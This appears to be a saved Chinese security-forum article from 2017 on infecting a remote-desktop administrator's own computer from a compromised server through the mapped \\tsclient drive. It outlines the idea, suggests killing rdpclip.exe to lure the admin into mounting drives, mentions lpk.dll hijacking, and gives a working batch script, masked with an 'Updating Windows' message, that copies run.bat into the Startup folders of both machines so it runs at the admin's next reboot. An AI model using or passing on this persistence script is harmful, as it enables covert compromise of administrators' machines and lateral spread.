@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>远程桌面反向感染管理个人机</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>远程桌面反向感染管理个人机</h1>
+
+<div class="meta">
+
+作者：darkmelody
+
+<br>
+
+发布时间：2017-06-30 11:30:26
+
+<br>
+
+浏览：14600
+
+&nbsp;&nbsp;
+
+评论：60
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">远程桌面反向感染管理个人机</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-06-30 11:30:26</span>
+<span class="meta_comments"><a href="articles-40753.html#comments">60</a></span>
+                        <span class="meta_author"><a href="members-profile-6968.html" title="darkmelody" rel="author" class="article-meta-data"><i class="fa fa-user"></i>darkmelody</a></span>
+                        <span class="meta_eyes">14600</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+前置条件<br>
+1.mstsc需要开启驱动器C盘（win2008及以上只需剪切板即可文件传输）<br>
+2.win2003 如果要复制文件必须开驱动器<br>
+<br>
+思路：<br>
+遍历tsclient的自启动目录 -》 添加执行程序 -》个人机重启 -》 上线<br>
+++<br>
+猥琐一些的思路：脚本找不到挂载磁盘的情况下直接结束rdpclip.exe 使管理员无法使用剪切板功能，他可能在修复时会挂载上磁盘<br>
+<br>
+++<br>
+<a href="https://www.t00ls.com/space-uid-5729.html" target="_blank"><span style="color:#ED7E13">@ptvip</span></a> 老司机思路，传lpk.dll<br>
+写bat脚本寻找所有挂载磁盘存在的exe文件，把每个目录都写一个lpk.dll<br>
+<strong>更新关于dll劫持<br>
+（lpk.dll只针对xp系统，高于xp的微软已经用KnownDLLs做了防范，需要发现其他的dll进行劫持）</strong><br>
+<br>
+++<br>
+<a href="https://www.t00ls.com/space-uid-11455.html" target="_blank"><span style="color:#ED7E13">@Solo_LD</span></a>&nbsp;&nbsp;结合蜜罐，反向搞黑客<div id="code0"><pre><code class="vb">@echo off<br>
+<br>
+echo Updating Windows ...<br>
+<br>
+@echo off<br>
+timeout 1 &gt;nul 2&gt;&amp;1<br>
+<br>
+mkdir \\tsclient\c\temp &gt;nul 2&gt;&amp;1<br>
+mkdir C:\temp &gt;nul 2&gt;&amp;1<br>
+<br>
+copy run.bat C:\temp &gt;nul 2&gt;&amp;1<br>
+copy run.bat \\tsclient\c\temp &gt;nul 2&gt;&amp;1<br>
+<br>
+del /q %TEMP%\temp_00.txt &gt;nul 2&gt;&amp;1<br>
+<br>
+set dirs=dir /a:d /b /s C:\users\*Startup*<br>
+set dirs2=dir /a:d /b /s \\tsclient\c\users\*startup*<br>
+<br>
+echo|%dirs%|findstr /i "Microsoft\Windows\Start Menu\Programs\Startup"&gt;&gt;"%TEMP%\temp_00.txt"<br>
+echo|%dirs2%|findstr /i "Microsoft\Windows\Start Menu\Programs\Startup"&gt;&gt;"%TEMP%\temp_00.txt"<br>
+<br>
+for /F "tokens=*" %%a in (%TEMP%\temp_00.txt) DO (<br>
+&nbsp; &nbsp; &nbsp; &nbsp; copy run.bat "%%a" &gt;nul 2&gt;&amp;1<br>
+&nbsp; &nbsp; &nbsp; &nbsp; copy C:\temp\run.bat "%%a" &gt;nul 2&gt;&amp;1<br>
+&nbsp; &nbsp; &nbsp; &nbsp; copy \\tsclient\c\temp\run.bat "%%a" &gt;nul 2&gt;&amp;1<br>
+)<br>
+<br>
+del /q %TEMP%\temp_00.txt &gt;nul 2&gt;&amp;1</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/69/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6968.html"><span>darkmelody</span></a><span class="posts">12篇文章</span><span class="posts">216篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">fͭͨ̓͋̊҉̸̡̡̮̪͉̣͉̣͇͖̪͖̲͚l͌̎̑ͣͣ̏̀̈́̄͏̶̷̧͇̻̱̰́k̛̯̝͔̰̬̱͔̲̠̤̠̝͚͎͉ͭ͑</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
